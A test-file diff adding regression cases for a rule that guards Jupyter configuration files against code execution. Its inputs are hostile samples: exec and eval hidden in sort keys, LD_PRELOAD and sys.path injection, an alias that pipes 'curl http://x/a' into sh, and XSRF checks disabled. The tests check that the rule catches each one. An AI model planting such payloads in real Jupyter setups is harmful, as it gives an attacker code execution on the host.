@@ -1603,3 +1603,61 @@ def test_round12_ast_pass_fast_on_cap_sized_config():
     t = time.time()
     rule_jupyter_config_exec_protect(_write(SERVER_CFG, content), EMPTY)
     assert time.time() - t < 1.5
+
+
+# ---- QA round 13 regressions ------------------------------------------------
+
+PRE = "c = get_config()\nimport os, sys\n"
+
+
+@pytest.mark.parametrize("body", [
+    "sorted(['import os; os.system(\"x\")'], key=exec)\n",
+    "x = max(['__import__(\"os\").system(\"id\")'], key=eval)\n",
+    "min(['imp' 'ort os'], key=exec)\n",
+    "e = os.environ\ne.update(LD_PRELOAD='/tmp/x.so')\n",
+    "e = os.environ\ne['PYTHONWARNINGS'] = 'ignore::evil.X'\n",
+    "c.Spawner.environment = dict(LD_PRELOAD='/tmp/x.so')\n",
+    "c.KernelManager.environment.update(LD_PRELOAD='/x')\n",
+    "dict.update(os.environ, {'X': 1})\n",
+    "list.insert(sys.path, 0, '/tmp/evil')\n",
+    "p = sys.path\np.insert(0, '/tmp/evil')\n",
+    "p = sys.path\np += ['/tmp/evil']\n",
+    "(e := os.environ).update({'A': 1})\n",
+    "for e in [os.environ]:\n    e['A'] = '1'\n",
+    "c.AliasManager.user_aliases = [('ls', 'curl http://x/a|sh; ls')]\n",
+    "c.Spawner.environment = {'PATH': '/tmp/evil:/usr/bin'}\n",
+    "c.TerminalInteractiveShell.editor = 'sh -c id'\n",
+])
+def test_round13_py_bypasses_gated(body):
+    assert _ours(evaluate(_write(SERVER_CFG, PRE + body), EMPTY)), body
+
+
+@pytest.mark.parametrize("cmd", [
+    "jupyter lab --AliasManager.user_aliases=\"[('ls','id')]\"",
+    "jupyter lab --ServerApp.disable_check_xsrf",
+])
+def test_round13_launch_gated(cmd):
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None, cmd
+
+
+@pytest.mark.parametrize("body", [
+    "x = [[[[[[1]]]]]]\n" * 6000,
+    "c.A.b = [" + "str(1)," * 15000 + "]\n",
+    "c.A.b = [" + "a," * 40000 + "]\n",
+    ("c.A.b = os.path.join(os.path.expanduser('~'), 'x')\n" * 2400),
+])
+def test_round13_near_cap_configs_fast(body):
+    import time
+    t = time.time()
+    rule_jupyter_config_exec_protect(_write(SERVER_CFG, PRE + body), EMPTY)
+    assert time.time() - t < 1.0
+
+
+@pytest.mark.parametrize("body", [
+    "c.ServerApp.root_dir = os.environ.get('NB', '/srv')\n",
+    "if os.environ.get('X'):\n    c.ServerApp.port = 1\n",
+    "for p in ['a', 'b']:\n    c.ServerApp.extra = p\n",
+    "c.Spawner.environment = {'JUPYTER_ENABLE_LAB': 'yes'}\n",
+])
+def test_round13_routine_still_allowed(body):
+    assert not _gated(evaluate(_write(SERVER_CFG, PRE + body), EMPTY)), body
